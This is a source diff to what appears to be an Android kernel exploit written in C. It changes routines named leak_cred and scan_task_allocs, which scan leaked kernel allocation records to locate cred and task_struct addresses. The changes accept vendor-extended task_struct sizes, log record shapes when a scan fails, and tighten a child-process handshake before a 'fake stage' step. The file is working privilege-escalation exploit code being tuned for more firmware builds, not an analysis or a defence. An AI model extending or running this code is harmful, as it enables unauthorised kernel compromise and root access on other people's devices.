@@ -756,6 +756,22 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
     return found;
 }
 
+/*
+ * task_struct_cachep's allocation size is sizeof(struct task_struct) plus the
+ * firmware's android_arch_task_struct_size extension (0, 512, 784, 1024 or
+ * 1280 bytes).  Profiles generated from boot.img alone carry the unextended
+ * BTF size, so accept the known extension range at the copy_process site.
+ */
+static int task_alloc_size_match(unsigned long long v)
+{
+    if (v == TASK_ALLOC_BYTES || v == TASK_ALLOC_ALT)
+        return 1;
+    if (TASK_ALLOC_BYTES >= 0x500 && v >= 0x1000 && v <= 0x2000 &&
+        v >= TASK_ALLOC_BYTES - 0x500 && v <= TASK_ALLOC_BYTES + 0x500)
+        return 1;
+    return 0;
+}
+
 static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
                             unsigned long long *out)
 {
@@ -775,8 +791,7 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         alloc = u64(b, i + 24);
         if (!is_kernel_ptr(ptr))
             continue;
-        if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES &&
-            req != TASK_ALLOC_ALT && alloc != TASK_ALLOC_ALT)
+        if (!task_alloc_size_match(req) && !task_alloc_size_match(alloc))
             continue;
         *out = ptr;
         found++;
@@ -785,12 +800,13 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
 }
 
 /*
- * TIMER_DIAG_TASK=1: print the parent's allocations in the task-struct size
- * range (and any record whose low21 matches the expected site), so the
- * task-leak derivation can be checked against the runtime record shape without
- * a compiled-in guess.
+ * Print the parent's allocations in the task-struct size range (and any
+ * record whose low21 matches the expected site).  Verbose records are gated
+ * by TIMER_DIAG_TASK; the summary is also emitted when the task scan misses,
+ * so a failed run records the observed low21/size shape.
  */
-static void diag_task_scan(const unsigned char *b, size_t n, int pid)
+static void diag_task_scan(const unsigned char *b, size_t n, int pid,
+                           int verbose)
 {
     int shown = 0, hits = 0;
     int low_hits = 0, size_hits = 0;
@@ -810,20 +826,20 @@ static void diag_task_scan(const unsigned char *b, size_t n, int pid)
         low = site & 0x1fffffULL;
         if (low == COPY_PROCESS_LOW21)
             low_hits++;
-        if (req >= 4000 && req <= 8192)
+        if ((req >= 4000 && req <= 8192) || (alloc >= 4000 && alloc <= 8192))
             size_hits++;
         if (low != COPY_PROCESS_LOW21 &&
             !(req >= 4000 && req <= 8192) &&
             !(alloc >= 4000 && alloc <= 8192))
             continue;
         hits++;
-        if (shown < 48)
+        if (verbose && shown < 48)
         {
             logf("[diag-task] low21=%#llx req=%llu alloc=%llu ptr=%#llx%s%s\n",
                  low, req, alloc, ptr,
                  low == COPY_PROCESS_LOW21 ? " low-match" : "",
-                 (req == TASK_ALLOC_BYTES || alloc == TASK_ALLOC_BYTES ||
-                  req == TASK_ALLOC_ALT || alloc == TASK_ALLOC_ALT) ? " size-match" : "");
+                 (task_alloc_size_match(req) || task_alloc_size_match(alloc))
+                     ? " size-match" : "");
             shown++;
         }
     }
@@ -3023,15 +3039,20 @@ static unsigned long long leak_cred(unsigned char *raw,
             c = scan_cred_allocs(raw, (size_t)n, (int)p, &site, &R);
             tc = scan_task_allocs(raw, (size_t)n, getpid(), &task);
             if (getenv("TIMER_DIAG_TASK"))
-                diag_task_scan(raw, (size_t)n, getpid());
+                diag_task_scan(raw, (size_t)n, getpid(), 1);
+            else if (tc == 0)
+                diag_task_scan(raw, (size_t)n, getpid(), 0);
         }
-        if (R && (!g_fake_stage || task))
+        if (R)
         {
             struct pollfd pf = {.fd = st[0], .events = POLLIN};
+            int hello_ok = 0;
 
             if (poll(&pf, 1, 2000) > 0 &&
                 read(st[0], &hello, sizeof(hello)) == sizeof(hello) &&
                 hello == CHILD_HELLO)
+                hello_ok = 1;
+            if (hello_ok && (!g_fake_stage || task))
             {
                 logf("[cred] attempt=%d child=%d R=%#llx site_low=%#llx "
                      "recs=%d task=%#llx task_recs=%d\n",
